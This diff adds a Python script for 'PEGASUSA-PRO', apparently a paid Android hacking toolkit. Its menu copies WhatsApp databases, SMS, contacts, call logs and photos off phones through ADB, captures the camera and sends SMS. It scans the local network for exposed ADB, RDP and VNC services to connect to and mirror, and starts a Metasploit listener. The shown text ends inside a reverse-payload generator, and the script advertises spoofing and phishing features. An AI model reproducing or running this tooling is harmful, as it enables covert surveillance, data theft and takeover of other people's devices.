@@ -1,0 +1,1338 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+import os
+import subprocess
+import time
+import sys
+import socket
+import shutil
+import platform
+import hashlib
+import base64
+import json
+import requests
+import threading
+import random
+from colorama import Fore, Style, init
+
+init(autoreset=True)
+colors = [Fore.CYAN, Fore.YELLOW, Fore.MAGENTA, Fore.GREEN, Fore.RED, Fore.LIGHTMAGENTA_EX]
+
+# Animation modules for enhanced UI
+class IllusionAnime:
+    @staticmethod
+    def typewriter_effect(text, color=Fore.CYAN, delay=0.05):
+        """Typewriter animation effect"""
+        for char in text:
+            print(color + char, end='', flush=True)
+            time.sleep(delay)
+        print()
+    
+    @staticmethod
+    def loading_animation(text="Loading", duration=3):
+        """Loading animation with dots"""
+        chars = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
+        end_time = time.time() + duration
+        while time.time() < end_time:
+            for char in chars:
+                print(f"\r{Fore.CYAN}{text} {char}", end='', flush=True)
+                time.sleep(0.1)
+        print(f"\r{Fore.GREEN}{text} ✓")
+    
+    @staticmethod
+    def banner_animation(lines, delay=0.3):
+        """Animated banner display"""
+        for line in lines:
+            print(line)
+            time.sleep(delay)
+    
+    @staticmethod
+    def coming_soon_banner():
+        """Animated 'Coming Soon' banner"""
+        banner_lines = [
+            Fore.YELLOW + "╔" + "═" * 70 + "╗",
+            Fore.CYAN + "║" + " " * 22 + "🚀 FEATURE COMING SOON 🚀" + " " * 23 + "║",
+            Fore.MAGENTA + "║" + " " * 19 + "This feature is under development" + " " * 20 + "║",
+            Fore.GREEN + "║" + " " * 17 + "Stay tuned for the next update!" + " " * 20 + "║",
+            Fore.RED + "║" + " " * 21 + "Thank you for your patience" + " " * 21 + "║",
+            Fore.YELLOW + "╚" + "═" * 70 + "╝"
+        ]
+        
+        os.system("clear" if os.name == "posix" else "cls")
+        IllusionAnime.banner_animation(banner_lines, 0.5)
+        
+        # Add some sparkle effects
+        sparkles = ["✨", "⭐", "🌟", "💫", "✨"]
+        for i in range(10):
+            sparkle = random.choice(sparkles)
+            print(f"\r{Fore.YELLOW}{sparkle} Feature will be available soon! {sparkle}", end='', flush=True)
+            time.sleep(0.3)
+        print()
+
+class IllusionColor:
+    @staticmethod
+    def rainbow_text(text):
+        """Apply rainbow colors to text"""
+        rainbow_colors = [Fore.RED, Fore.YELLOW, Fore.GREEN, Fore.CYAN, Fore.BLUE, Fore.MAGENTA]
+        colored_text = ""
+        for i, char in enumerate(text):
+            colored_text += rainbow_colors[i % len(rainbow_colors)] + char
+        return colored_text
+    
+    @staticmethod
+    def gradient_banner(text, width=72):
+        """Create gradient colored banner"""
+        lines = []
+        lines.append(Fore.RED + "╔" + "═" * (width-2) + "╗")
+        
+        # Center the text
+        padding = (width - len(text) - 2) // 2
+        remaining = width - len(text) - padding - 2
+        centered_text = " " * padding + text + " " * remaining
+        lines.append(Fore.YELLOW + "║" + centered_text + "║")
+        
+        lines.append(Fore.GREEN + "╚" + "═" * (width-2) + "╝")
+        return lines
+
+def get_hwid():
+    try:
+        if platform.system().lower() == "linux":
+            return os.popen("cat /etc/machine-id").read().strip()
+        elif platform.system().lower() == "windows":
+            return os.popen("wmic csproduct get uuid").read().splitlines()[1].strip()
+        else:
+            return platform.node()
+    except:
+        return "UNKNOWN-HWID"
+
+def generate_license_key(hwid):
+    return hashlib.sha256(hwid.encode()).hexdigest()[:16].upper()
+
+def license_lock():
+    os.system("clear" if os.name == "posix" else "cls")
+    hwid = get_hwid()
+    expected_key = generate_license_key(hwid)
+
+    banner = [
+        colors[1] + "╔" + "═" * 70 + "╗",
+        colors[2] + "║" + " " * 17 + "PEGASUSA-PRO v2.7 ENHANCED VERSION" + " " * 19 + "║",
+        colors[3] + "║" + " " * 20 + "Developed by: @Hackethics_138" + " " * 21 + "║",
+        colors[0] + "║" + " " * 16 + "Buy License to Unlock the Tool Access" + " " * 17 + "║",
+        colors[5] + "╚" + "═" * 70 + "╝"
+    ]
+    for line in banner:
+        print(line)
+        time.sleep(0.2)
+    print()
+
+    key = input(Fore.YELLOW + "[🔐] Enter Encrypted License Key: ").strip()
+
+    try:
+        decoded_key = base64.b64decode(key).decode("utf-8")
+    except:
+        print(Fore.RED + "\n[✗] Invalid Base64 format!")
+        print(Fore.CYAN + "[💡] Contact: " + Fore.MAGENTA + "t.me/hackethics_138\n")
+        sys.exit()
+
+    if decoded_key != expected_key:
+        print(Fore.RED + "\n[❌] License Invalid or Not for This Device!")
+        print(Fore.CYAN + "[💡] Contact to Buy License: " + Fore.MAGENTA + "t.me/hackethics_138\n")
+        sys.exit()
+    else:
+        print(Fore.GREEN + "\n[✓] License Verified. Launching Tool...")
+        time.sleep(1)
+
+required_tools = ["adb", "scrcpy", "qrencode", "nmap"]
+def check_dependencies():
+    for tool in required_tools:
+        if not shutil.which(tool):
+            print(Fore.YELLOW + f"[!] Installing: {tool}")
+            os.system(f"sudo apt install -y {tool}")
+
+def animate_banner():
+    frames = [
+        colors[0] + "╔" + "═" * 72 + "╗",
+        colors[1] + "║" + " " * 18 + "PEGASUSA-PRO v2.7 ENHANCED RELEASE" + " " * 20 + "║",
+        colors[2] + "║" + " " * 24 + "Android PenTest Toolkit" + " " * 25 + "║",
+        colors[3] + "║" + " " * 14 + "Coded By: Vikash Jangir | Team Hackethics138" + " " * 14 + "║",
+        colors[4] + "║" + " " * 17 + "Enhanced with New Features & Animations" + " " * 16 + "║",
+        colors[5] + "╚" + "═" * 72 + "╝"
+    ]
+    os.system("clear" if os.name == "posix" else "cls")
+    for frame in frames:
+        print(frame)
+        time.sleep(0.1)
+    print("\n" * 0)
+
+def show_menu():
+    animate_banner()
+    options = [
+        "[1] Show Devices", "[2] Network Scan",
+        "[3] ADB Wi-Fi Auto Connect", "[4] Disconnect",
+        "[5] Generate Payload", "[6] Start Listener",
+        "[7] Install APK", "[8] Uninstall App",
+        "[9] List Packages", "[10] ADB Shell",
+        "[11] Screenshot", "[12] Pull DCIM",
+        "[13] Push file.txt", "[14] Screen Mirror",
+        "[15] QR Generator", "[16] Reboot",
+        "[17] Shutdown", "[18] Battery Info",
+        "[19] Device Info", "[20] Processes",
+        "[21] Record Screen", "[22] WhatsApp DB",
+        "[23] Capture Camera", "[24] Send SMS",
+        "[25] Extract Contacts", "[26] Extract SMS",
+        "[27] Call Logs", "[28] Select ADB Device",
+        "[29] ADB QR WiFi Pair + Mirror", "[30] Extract Photos",
+        "[31] Connect via IP (No USB)", "[32] Wi-Fi ADB Connect (No Cable)",
+        "[33] Port Forwarding Manager", "[34] ADB WiFi File Share",
+        "[35] Call Spoofing (Coming Soon)", "[36] Email Spoofing (Coming Soon)",
+        "[37] Local Network Screen Mirror", "[Q] Quit"
+    ]
+    
+    # Display options in aligned format
+    for i in range(0, len(options), 2):
+        left_option = options[i] if i < len(options) else ""
+        right_option = options[i + 1] if i + 1 < len(options) else ""
+        print(Fore.WHITE + f"{left_option:<36} {right_option}")
+    print()
+
+def execute_option(option):
+    try:
+        if option == "1":
+            os.system("adb devices")
+        elif option == "2":
+            os.system("nmap -sn 192.168.0.0/24")
+        elif option == "3":
+            adb_wifi_autoconnect()
+        elif option == "4":
+            os.system("adb disconnect")
+        elif option == "5":
+            generate_payload_enhanced()
+        elif option == "6":
+            os.system("msfconsole")
+        elif option == "7":
+            path = input("APK Path: ")
+            os.system(f"adb install {path}")
+        elif option == "8":
+            pkg = input("Package: ")
+            os.system(f"adb uninstall {pkg}")
+        elif option == "9":
+            os.system("adb shell pm list packages")
+        elif option == "10":
+            os.system("adb shell")
+        elif option == "11":
+            os.system("adb shell screencap /sdcard/screen.png && adb pull /sdcard/screen.png")
+        elif option == "12":
+            os.system("adb pull /sdcard/DCIM")
+        elif option == "13":
+            os.system("adb push file.txt /sdcard/")
+        elif option == "14":
+            os.system("scrcpy")
+        elif option == "15":
+            url = input("Link: ")
+            os.system(f"qrencode -o qr.png '{url}' && xdg-open qr.png")
+        elif option == "16":
+            os.system("adb reboot")
+        elif option == "17":
+            os.system("adb shell reboot -p")
+        elif option == "18":
+            os.system("adb shell dumpsys battery")
+        elif option == "19":
+            os.system("adb shell getprop")
+        elif option == "20":
+            os.system("adb shell ps")
+        elif option == "21":
+            os.system("adb shell screenrecord /sdcard/record.mp4 && adb pull /sdcard/record.mp4")
+        elif option == "22":
+            os.system("adb pull /sdcard/WhatsApp/Databases/")
+        elif option == "23":
+            print(Fore.YELLOW + "[*] Opening camera and capturing image...")
+            os.system("adb shell am start -a android.media.action.IMAGE_CAPTURE")
+            time.sleep(4)
+            timestamp = str(int(time.time()))
+            img_path = f"/sdcard/captured_{timestamp}.jpg"
+            os.makedirs("Captured_Images", exist_ok=True)
+            os.system(f"adb shell screencap -p {img_path}")
+            os.system(f"adb pull {img_path} Captured_Images/")
+            print(Fore.GREEN + f"[✓] Captured image saved in Captured_Images/")
+        elif option == "24":
+            number = input("Phone number: ")
+            msg = input("Message: ")
+            os.system(f'adb shell am start -a android.intent.action.SENDTO -d sms:{number} --es sms_body "{msg}" --ez exit_on_sent true')
+        elif option == "25":
+            os.system("adb shell content query --uri content://contacts/phones/")
+        elif option == "26":
+            os.system("adb shell content query --uri content://sms/")
+        elif option == "27":
+            os.system("adb shell content query --uri content://call_log/calls/")
+        elif option == "28":
+            select_adb_device()
+        elif option == "29":
+            adb_qr_pair_and_mirror_wan()
+        elif option == "30":
+            extract_photos()
+        elif option == "31":
+            ip = input("Enter target device IP: ")
+            os.system(f"adb connect {ip}:5555")
+        elif option == "32":
+            print(Fore.YELLOW + "[*] Checking USB connection...")
+            os.system("adb devices")
+            print(Fore.YELLOW + "[*] Restarting in TCP mode...")
+            os.system("adb tcpip 5555")
+            time.sleep(2)
+            ip = os.popen("adb shell ip route | awk '{print $9}'").read().strip()
+            if ip:
+                print(Fore.GREEN + f"[*] Phone IP: {ip}")
+                os.system(f"adb connect {ip}:5555")
+                os.system("adb devices")
+            else:
+                print(Fore.RED + "[!] IP not found. Make sure USB is connected and WiFi is ON.")
+        elif option == "33":
+            port_forwarding_manager()
+        elif option == "34":
+            adb_wifi_file_share()
+        elif option == "35":
+            call_spoofing_coming_soon()
+        elif option == "36":
+            email_spoofing_coming_soon()
+        elif option == "37":
+            local_network_screen_mirror()
+        elif option.lower() == "q":
+            print(Fore.CYAN + "Exiting...")
+            sys.exit()
+        else:
+            print(Fore.RED + "[!] Invalid option.")
+    except Exception as e:
+        print(Fore.RED + f"[!] Error: {e}")
+
+# NEW FEATURE 1: ADB WiFi File Share (No QR Code)
+def adb_wifi_file_share():
+    """Generate shareable script for ADB WiFi connection without QR code"""
+    print(Fore.CYAN + "\n" + "=" * 72)
+    print(Fore.CYAN + "                  ADB WiFi File Share (No QR Code Required)")
+    print(Fore.CYAN + "=" * 72)
+    
+    IllusionAnime.typewriter_effect("🚀 Generating shareable connection files...", Fore.GREEN)
+    
+    print(Fore.YELLOW + "\n[1] Generate .sh script (for Termux)")
+    print(Fore.YELLOW + "[2] Generate .bat script (for Windows)")
+    print(Fore.YELLOW + "[3] Generate .py script (for Python)")
+    print(Fore.YELLOW + "[4] Generate all formats")
+    
+    choice = input(Fore.CYAN + "\nSelect format: ").strip()
+    
+    # Get device IP
+    print(Fore.CYAN + "\n[*] Detecting device IP...")
+    device_ip = get_device_ip()
+    
+    if not device_ip:
+        device_ip = input(Fore.YELLOW + "Enter device IP manually: ").strip()
+    
+    if choice in ["1", "4"]:
+        generate_sh_script(device_ip)
+    if choice in ["2", "4"]:
+        generate_bat_script(device_ip)
+    if choice in ["3", "4"]:
+        generate_py_script(device_ip)
+    
+    print(Fore.GREEN + "\n[✓] Files generated successfully!")
+    print(Fore.CYAN + "[*] You can now share these files via WhatsApp, ShareIt, etc.")
+    print(Fore.YELLOW + "[*] Recipients can run the file to connect ADB over WiFi")
+
+def get_device_ip():
+    """Get connected device IP"""
+    try:
+        result = os.popen("adb shell ip route | grep wlan | awk '{print $9}' | head -1").read().strip()
+        if result:
+            print(Fore.GREEN + f"[✓] Device IP detected: {result}")
+            return result
+    except:
+        pass
+    return None
+
+def generate_sh_script(device_ip):
+    """Generate shell script for Termux"""
+    script_content = f"""#!/bin/bash
+# PEGASUSA-PRO ADB WiFi Connect Script
+# Generated by PEGASUSA-PRO v2.7
+
+echo "🚀 PEGASUSA-PRO ADB WiFi Connector"
+echo "=================================="
+
+# Check if ADB is installed
+if ! command -v adb &> /dev/null; then
+    echo "❌ ADB not found. Installing..."
+    pkg install android-tools -y
+fi
+
+# Enable TCP mode (requires USB connection first time)
+echo "📱 Setting up ADB TCP mode..."
+adb tcpip 5555
+
+# Wait for TCP mode to initialize
+sleep 3
+
+# Connect to device
+echo "🔗 Connecting to device at {device_ip}:5555..."
+adb connect {device_ip}:5555
+
+# Check connection status
+if adb devices | grep -q "{device_ip}:5555"; then
+    echo "✅ ADB WiFi connection successful!"
+    echo "📱 Device connected: {device_ip}:5555"
+    echo "🎯 You can now disconnect USB cable"
+    adb devices
+else
+    echo "❌ Connection failed!"
+    echo "💡 Make sure:"
+    echo "   - Device is connected via USB first"
+    echo "   - WiFi debugging is enabled"
+    echo "   - Both devices are on same network"
+fi
+
+echo ""
+echo "🔧 PEGASUSA-PRO - Advanced Android Toolkit"
+echo "📧 Contact: t.me/hackethics_138"
+"""
+    
+    with open("adb_wifi_connect.sh", "w") as f:
+        f.write(script_content)
+    
+    os.chmod("adb_wifi_connect.sh", 0o755)
+    print(Fore.GREEN + "[✓] Generated: adb_wifi_connect.sh")
+
+def generate_bat_script(device_ip):
+    """Generate batch script for Windows"""
+    script_content = f"""@echo off
+REM PEGASUSA-PRO ADB WiFi Connect Script
+REM Generated by PEGASUSA-PRO v2.7
+
+echo 🚀 PEGASUSA-PRO ADB WiFi Connector
+echo ==================================
+
+REM Check if ADB is in PATH
+adb version >nul 2>&1
+if errorlevel 1 (
+    echo ❌ ADB not found in PATH!
+    echo 💡 Please install Android SDK Platform Tools
+    echo 🔗 Download: https://developer.android.com/studio/releases/platform-tools
+    pause
+    exit /b 1
+)
+
+REM Enable TCP mode
+echo 📱 Setting up ADB TCP mode...
+adb tcpip 5555
+
+REM Wait for TCP mode
+timeout /t 3 /nobreak >nul
+
+REM Connect to device
+echo 🔗 Connecting to device at {device_ip}:5555...
+adb connect {device_ip}:5555
+
+REM Check connection
+adb devices | findstr "{device_ip}:5555" >nul
+if %errorlevel% equ 0 (
+    echo ✅ ADB WiFi connection successful!
+    echo 📱 Device connected: {device_ip}:5555
+    echo 🎯 You can now disconnect USB cable
+    adb devices
+) else (
+    echo ❌ Connection failed!
+    echo 💡 Make sure:
+    echo    - Device is connected via USB first
+    echo    - WiFi debugging is enabled
+    echo    - Both devices are on same network
+)
+
+echo.
+echo 🔧 PEGASUSA-PRO - Advanced Android Toolkit
+echo 📧 Contact: t.me/hackethics_138
+pause
+"""
+    
+    with open("adb_wifi_connect.bat", "w") as f:
+        f.write(script_content)
+    
+    print(Fore.GREEN + "[✓] Generated: adb_wifi_connect.bat")
+
+def generate_py_script(device_ip):
+    """Generate Python script for cross-platform"""
+    script_content = f"""#!/usr/bin/env python3
+# PEGASUSA-PRO ADB WiFi Connect Script
+# Generated by PEGASUSA-PRO v2.7
+
+import os
+import sys
+import time
+import subprocess
+import shutil
+
+def check_adb():
+    \"\"\"Check if ADB is available\"\"\"
+    return shutil.which("adb") is not None
+
+def run_command(cmd):
+    \"\"\"Run shell command and return output\"\"\"
+    try:
+        result = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+        return result.returncode == 0, result.stdout, result.stderr
+    except Exception as e:
+        return False, "", str(e)
+
+def main():
+    print("🚀 PEGASUSA-PRO ADB WiFi Connector")
+    print("==================================")
+    
+    # Check ADB
+    if not check_adb():
+        print("❌ ADB not found!")
+        print("💡 Please install Android SDK Platform Tools")
+        print("🔗 Download: https://developer.android.com/studio/releases/platform-tools")
+        input("Press Enter to exit...")
+        sys.exit(1)
+    
+    # Enable TCP mode
+    print("📱 Setting up ADB TCP mode...")
+    success, output, error = run_command("adb tcpip 5555")
+    
+    if not success:
+        print(f"❌ Failed to enable TCP mode: {{error}}")
+        input("Press Enter to exit...")
+        sys.exit(1)
+    
+    # Wait for TCP mode
+    print("⏳ Waiting for TCP mode to initialize...")
+    time.sleep(3)
+    
+    # Connect to device
+    device_ip = "{device_ip}"
+    print(f"🔗 Connecting to device at {{device_ip}}:5555...")
+    
+    success, output, error = run_command(f"adb connect {{device_ip}}:5555")
+    
+    # Check connection status
+    success, devices_output, _ = run_command("adb devices")
+    
+    if success and device_ip in devices_output:
+        print("✅ ADB WiFi connection successful!")
+        print(f"📱 Device connected: {{device_ip}}:5555")
+        print("🎯 You can now disconnect USB cable")
+        print("\\n📱 Connected devices:")
+        print(devices_output)
+    else:
+        print("❌ Connection failed!")
+        print("💡 Make sure:")
+        print("   - Device is connected via USB first")
+        print("   - WiFi debugging is enabled")
+        print("   - Both devices are on same network")
+    
+    print("\\n🔧 PEGASUSA-PRO - Advanced Android Toolkit")
+    print("📧 Contact: t.me/hackethics_138")
+    input("\\nPress Enter to exit...")
+
+if __name__ == "__main__":
+    main()
+"""
+    
+    with open("adb_wifi_connect.py", "w") as f:
+        f.write(script_content)
+    
+    os.chmod("adb_wifi_connect.py", 0o755)
+    print(Fore.GREEN + "[✓] Generated: adb_wifi_connect.py")
+
+# NEW FEATURE 2: Call Spoofing Coming Soon
+def call_spoofing_coming_soon():
+    """Display animated banner for call spoofing feature"""
+    IllusionAnime.coming_soon_banner()
+    
+    # Custom call spoofing banner
+    print("\n")
+    call_banner = IllusionColor.gradient_banner("📞 CALL SPOOFING FEATURE", 72)
+    for line in call_banner:
+        print(line)
+        time.sleep(0.3)
+    
+    print(Fore.CYAN + "\n🔥 Upcoming Features:")
+    features = [
+        "• Caller ID Spoofing",
+        "• Voice Changer Integration", 
+        "• Call Recording",
+        "• Number Masking",
+        "• SIP Protocol Support"
+    ]
+    
+    for feature in features:
+        IllusionAnime.typewriter_effect(feature, Fore.YELLOW, 0.03)
+        time.sleep(0.2)
+    
+    print(Fore.MAGENTA + "\n💡 This feature will be available in the next update!")
+    print(Fore.CYAN + "📧 Contact for early access: t.me/hackethics_138")
+
+# NEW FEATURE 3: Email Spoofing Coming Soon  
+def email_spoofing_coming_soon():
+    """Display animated banner for email spoofing feature"""
+    IllusionAnime.coming_soon_banner()
+    
+    # Custom email spoofing banner
+    print("\n")
+    email_banner = IllusionColor.gradient_banner("📧 EMAIL SPOOFING FEATURE", 72)
+    for line in email_banner:
+        print(line)
+        time.sleep(0.3)
+    
+    print(Fore.CYAN + "\n🔥 Upcoming Features:")
+    features = [
+        "• SMTP Server Spoofing",
+        "• Email Header Manipulation",
+        "• Phishing Email Templates",
+        "• Bulk Email Sender",
+        "• Email Tracking & Analytics"
+    ]
+    
+    for feature in features:
+        IllusionAnime.typewriter_effect(feature, Fore.YELLOW, 0.03)
+        time.sleep(0.2)
+    
+    print(Fore.MAGENTA + "\n💡 This feature will be available in the next update!")
+    print(Fore.CYAN + "📧 Contact for early access: t.me/hackethics_138")
+
+# NEW FEATURE 4: Local Network Screen Mirror
+def local_network_screen_mirror():
+    """Mirror screens of devices on local network"""
+    print(Fore.CYAN + "\n" + "=" * 72)
+    print(Fore.CYAN + "                      LOCAL NETWORK SCREEN MIRROR")
+    print(Fore.CYAN + "=" * 72)
+    
+    IllusionAnime.loading_animation("Scanning local network", 3)
+    
+    print(Fore.YELLOW + "\n[1] Scan for Android devices")
+    print(Fore.YELLOW + "[2] Scan for Windows PCs")
+    print(Fore.YELLOW + "[3] Scan for Smart TVs")
+    print(Fore.YELLOW + "[4] Scan all devices")
+    print(Fore.YELLOW + "[5] Connect to specific IP")
+    
+    choice = input(Fore.CYAN + "\nSelect scan type: ").strip()
+    
+    if choice == "1":
+        scan_android_devices()
+    elif choice == "2":
+        scan_windows_devices()
+    elif choice == "3":
+        scan_smart_tvs()
+    elif choice == "4":
+        scan_all_devices()
+    elif choice == "5":
+        connect_specific_ip()
+    else:
+        print(Fore.RED + "[!] Invalid choice")
+
+def scan_android_devices():
+    """Scan for Android devices on network"""
+    print(Fore.CYAN + "\n[*] Scanning for Android devices...")
+    IllusionAnime.loading_animation("Discovering Android devices", 2)
+    
+    # Get network range
+    network = get_network_range()
+    
+    print(Fore.YELLOW + f"[*] Scanning network: {network}")
+    
+    # Scan for devices with ADB port open
+    android_devices = []
+    
+    # Use nmap to scan for port 5555 (ADB)
+    cmd = f"nmap -p 5555 --open {network} | grep -B 4 'open'"
+    result = os.popen(cmd).read()
+    
+    if result:
+        print(Fore.GREEN + "[✓] Found Android devices:")
+        lines = result.split('\n')
+        for line in lines:
+            if "Nmap scan report" in line:
+                ip = line.split()[-1].replace('(', '').replace(')', '')
+                android_devices.append(ip)
+                print(Fore.CYAN + f"  📱 {ip}")
+    
+    if android_devices:
+        print(Fore.YELLOW + "\n[*] Select device to mirror:")
+        for i, device in enumerate(android_devices):
+            print(f"[{i+1}] {device}")
+        
+        try:
+            choice = int(input(Fore.CYAN + "Select device: ")) - 1
+            selected_ip = android_devices[choice]
+            mirror_android_device(selected_ip)
+        except:
+            print(Fore.RED + "[!] Invalid selection")
+    else:
+        print(Fore.RED + "[!] No Android devices found with ADB enabled")
+
+def scan_windows_devices():
+    """Scan for Windows devices with screen sharing enabled"""
+    print(Fore.CYAN + "\n[*] Scanning for Windows devices...")
+    IllusionAnime.loading_animation("Discovering Windows PCs", 2)
+    
+    network = get_network_range()
+    
+    # Scan for RDP port (3389) and VNC ports (5900-5910)
+    ports = "3389,5900-5910"
+    cmd = f"nmap -p {ports} --open {network}"
+    
+    print(Fore.YELLOW + f"[*] Scanning for RDP/VNC on: {network}")
+    result = os.popen(cmd).read()
+    
+    if "open" in result:
+        print(Fore.GREEN + "[✓] Found Windows devices with screen sharing:")
+        print(result)
+        
+        ip = input(Fore.YELLOW + "Enter IP to connect: ").strip()
+        if ip:
+            connect_windows_device(ip)
+    else:
+        print(Fore.RED + "[!] No Windows devices found with screen sharing enabled")
+
+def scan_smart_tvs():
+    """Scan for Smart TVs and casting devices"""
+    print(Fore.CYAN + "\n[*] Scanning for Smart TVs...")
+    IllusionAnime.loading_animation("Discovering Smart TVs", 2)
+    
+    network = get_network_range()
+    
+    # Common Smart TV ports
+    tv_ports = "8008,8009,8080,9000,7001"
+    cmd = f"nmap -p {tv_ports} --open {network}"
+    
+    print(Fore.YELLOW + f"[*] Scanning for Smart TVs on: {network}")
+    result = os.popen(cmd).read()
+    
+    if "open" in result:
+        print(Fore.GREEN + "[✓] Found potential Smart TV devices:")
+        print(result)
+        
+        print(Fore.CYAN + "\n[*] Attempting to discover Chromecast/Android TV devices...")
+        # Try to discover Chromecast devices
+        discover_chromecast()
+    else:
+        print(Fore.RED + "[!] No Smart TV devices found")
+
+def scan_all_devices():
+    """Comprehensive scan of all network devices"""
+    print(Fore.CYAN + "\n[*] Performing comprehensive network scan...")
+    IllusionAnime.loading_animation("Scanning all devices", 3)
+    
+    network = get_network_range()
+    
+    print(Fore.YELLOW + f"[*] Network range: {network}")
+    
+    # Comprehensive port scan
+    print(Fore.CYAN + "\n[*] Scanning for various services...")
+    
+    services = {
+        "Android ADB": "5555",
+        "Windows RDP": "3389", 
+        "VNC": "5900-5910",
+        "Smart TV": "8008,8009,8080",
+        "SSH": "22",
+        "HTTP": "80,8080",
+        "HTTPS": "443"
+    }
+    
+    for service, ports in services.items():
+        print(Fore.YELLOW + f"[*] Scanning for {service}...")
+        cmd = f"nmap -p {ports} --open {network} | grep -B 2 'open'"
+        result = os.popen(cmd).read()
+        
+        if result:
+            print(Fore.GREEN + f"[✓] Found {service} devices:")
+            print(result)
+        
+        time.sleep(0.5)
+
+def connect_specific_ip():
+    """Connect to a specific IP address"""
+    ip = input(Fore.YELLOW + "Enter target IP address: ").strip()
+    
+    if not ip:
+        print(Fore.RED + "[!] No IP provided")
+        return
+    
+    print(Fore.CYAN + f"\n[*] Analyzing {ip}...")
+    
+    # Port scan to determine device type
+    cmd = f"nmap -p 22,80,443,3389,5555,5900,8008,8080 {ip}"
+    result = os.popen(cmd).read()
+    
+    print(Fore.YELLOW + "[*] Open ports:")
+    print(result)
+    
+    print(Fore.CYAN + "\n[*] Connection options:")
+    print(Fore.YELLOW + "[1] ADB Connect (Android)")
+    print(Fore.YELLOW + "[2] RDP Connect (Windows)")
+    print(Fore.YELLOW + "[3] VNC Connect")
+    print(Fore.YELLOW + "[4] Web Interface")
+    
+    choice = input(Fore.CYAN + "Select connection type: ").strip()
+    
+    if choice == "1":
+        mirror_android_device(ip)
+    elif choice == "2":
+        connect_windows_device(ip)
+    elif choice == "3":
+        connect_vnc(ip)
+    elif choice == "4":
+        open_web_interface(ip)
+
+def get_network_range():
+    """Get current network range"""
+    try:
+        # Get default gateway
+        gateway = os.popen("ip route | grep default | awk '{print $3}'").read().strip()
+        if gateway:
+            # Convert to network range (assuming /24)
+            network_base = '.'.join(gateway.split('.')[:-1])
+            return f"{network_base}.0/24"
+    except:
+        pass
+    
+    return "192.168.1.0/24"  # Default fallback
+
+def mirror_android_device(ip):
+    """Mirror Android device screen"""
+    print(Fore.CYAN + f"\n[*] Connecting to Android device: {ip}")
+    
+    # Try to connect via ADB
+    result = os.system(f"adb connect {ip}:5555")
+    
+    if result == 0:
+        print(Fore.GREEN + "[✓] ADB connection successful!")
+        
+        # Start screen mirroring
+        mirror = input(Fore.YELLOW + "Start screen mirroring? (y/n): ").strip().lower()
+        if mirror == 'y':
+            print(Fore.CYAN + "[*] Starting screen mirror...")
+            os.system(f"scrcpy -s {ip}:5555")
+    else:
+        print(Fore.RED + "[!] ADB connection failed")
+        print(Fore.YELLOW + "[*] Make sure ADB debugging is enabled on the device")
+
+def connect_windows_device(ip):
+    """Connect to Windows device via RDP"""
+    print(Fore.CYAN + f"\n[*] Connecting to Windows device: {ip}")
+    
+    username = input(Fore.YELLOW + "Enter username (or press Enter for default): ").strip()
+    
+    if shutil.which("rdesktop"):
+        if username:
+            os.system(f"rdesktop -u {username} {ip}")
+        else:
+            os.system(f"rdesktop {ip}")
+    elif shutil.which("xfreerdp"):
+        if username:
+            os.system(f"xfreerdp /u:{username} /v:{ip}")
+        else:
+            os.system(f"xfreerdp /v:{ip}")
+    else:
+        print(Fore.RED + "[!] RDP client not found")
+        print(Fore.YELLOW + "[*] Install rdesktop or freerdp: sudo apt install rdesktop")
+
+def connect_vnc(ip):
+    """Connect via VNC"""
+    print(Fore.CYAN + f"\n[*] Connecting to VNC server: {ip}")
+    
+    port = input(Fore.YELLOW + "Enter VNC port (default 5900): ").strip()
+    if not port:
+        port = "5900"
+    
+    if shutil.which("vncviewer"):
+        os.system(f"vncviewer {ip}::{port}")
+    else:
+        print(Fore.RED + "[!] VNC viewer not found")
+        print(Fore.YELLOW + "[*] Install VNC viewer: sudo apt install tigervnc-viewer")
+
+def open_web_interface(ip):
+    """Open web interface"""
+    print(Fore.CYAN + f"\n[*] Opening web interface for: {ip}")
+    
+    port = input(Fore.YELLOW + "Enter port (default 80): ").strip()
+    if not port:
+        port = "80"
+    
+    url = f"http://{ip}:{port}"
+    print(Fore.GREEN + f"[*] Opening: {url}")
+    os.system(f"xdg-open {url}")
+
+def discover_chromecast():
+    """Discover Chromecast devices on network"""
+    try:
+        print(Fore.CYAN + "[*] Searching for Chromecast devices...")
+        # This would require additional libraries like pychromecast
+        print(Fore.YELLOW + "[!] Chromecast discovery requires additional setup")
+        print(Fore.CYAN + "[*] Install pychromecast: pip install pychromecast")
+    except:
+        pass
+
+# ENHANCED SUPPORT FUNCTIONS (keeping existing ones)
+def adb_wifi_autoconnect():
+    os.system("adb tcpip 5555")
+    ip = os.popen("adb shell ip route | awk '{print $9}'").read().strip()
+    if ip:
+        print(Fore.GREEN + f"[+] Connecting to {ip}")
+        os.system(f"adb connect {ip}:5555")
+    else:
+        print(Fore.RED + "[✗] Could not detect device IP.")
+
+def generate_payload_enhanced():
+    """Enhanced payload generation with proper LHOST and LPORT input"""
+    print(Fore.CYAN + "\n[*] Enhanced Payload Generator")
+    print(Fore.YELLOW + "=" * 50)
+    
+    # Get LHOST
+    print(Fore.CYAN + "\n[1] Auto-detect local IP")
+    print(Fore.CYAN + "[2] Enter custom LHOST")
+    print(Fore.CYAN + "[3] Use port forwarding service")
+    
+    choice = input(Fore.YELLOW + "\nSelect LHOST option: ").strip()
+    
+    if choice == "1":
+        # Auto-detect local IP
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect(("8.8.8.8", 80))
+            lhost = s.getsockname()[0]
+            s.close()
+            print(Fore.GREEN + f"[✓] Auto-detected LHOST: {lhost}")
+        except:
+            lhost = input(Fore.YELLOW + "Auto-detection failed. Enter LHOST manually: ").strip()
+    elif choice == "2":
+        lhost = input(Fore.YELLOW + "Enter LHOST: ").strip()
+    elif choice == "3":
+        lhost = setup_port_forwarding_for_payload()
+    else:
+        print(Fore.RED + "[!] Invalid choice. Using auto-detection...")
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect(("8.8.8.8", 80))
+            lhost = s.getsockname()[0]
+            s.close()
+        except:
+            lhost = "127.0.0.1"
+    
+    # Get LPORT
+    lport = input(Fore.YELLOW + "Enter LPORT (default 4444): ").strip()
+    if not lport:
+        lport = "4444"
+    
+    # Get payload name
+    payload_name = input(Fore.YELLOW + "Enter payload name (default: payload): ").strip()
+    if not payload_name:
+        payload_name = "payload"
+    
+    # Generate payload
+    print(Fore.CYAN + f"\n[*] Generating payload...")
+    print(Fore.YELLOW + f"LHOST: {lhost}")
+    print(Fore.YELLOW + f"LPORT: {lport}")
